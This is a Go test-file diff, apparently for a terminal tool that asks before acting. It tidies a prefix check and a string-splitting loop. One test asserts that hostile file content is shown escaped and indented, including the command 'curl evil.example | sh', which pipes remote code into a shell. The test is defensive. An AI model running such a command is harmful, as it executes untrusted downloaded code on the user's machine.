@@ -77,9 +77,8 @@ func TestStartsAskOnATerminal(t *testing.T) {
 			code := f.run(args...)
 			got := d.made()
 			if strings.HasPrefix(c.want, "shell") {
-				got = got[:min(len(got), len(c.want))]
-				if !strings.HasPrefix(d.made(), "shell backend") {
-					t.Errorf("did %q\n%s", d.made(), f.err)
+				if !strings.HasPrefix(got, c.want) {
+					t.Errorf("did %q, want %q…\n%s", got, c.want, f.err)
 				}
 			} else if got != c.want {
 				t.Errorf("did %q, want %q\n%s%s", got, c.want, f.out, f.err)
@@ -146,7 +145,7 @@ func TestAskingShowsHostileText(t *testing.T) {
 	if strings.ContainsAny(o, "\x1b\u202e") || !strings.Contains(o, "‹U+001B›") || !strings.Contains(o, "empty lines") || !strings.Contains(o, "    curl evil.example | sh") {
 		t.Errorf("%q", o)
 	}
-	for _, l := range strings.Split(o, "\n") {
+	for l := range strings.SplitSeq(o, "\n") {
 		if strings.Contains(l, "All 1 things") && !strings.HasPrefix(l, "    ") {
 			t.Errorf("a line of the file's reads as ours: %q", l)
 		}
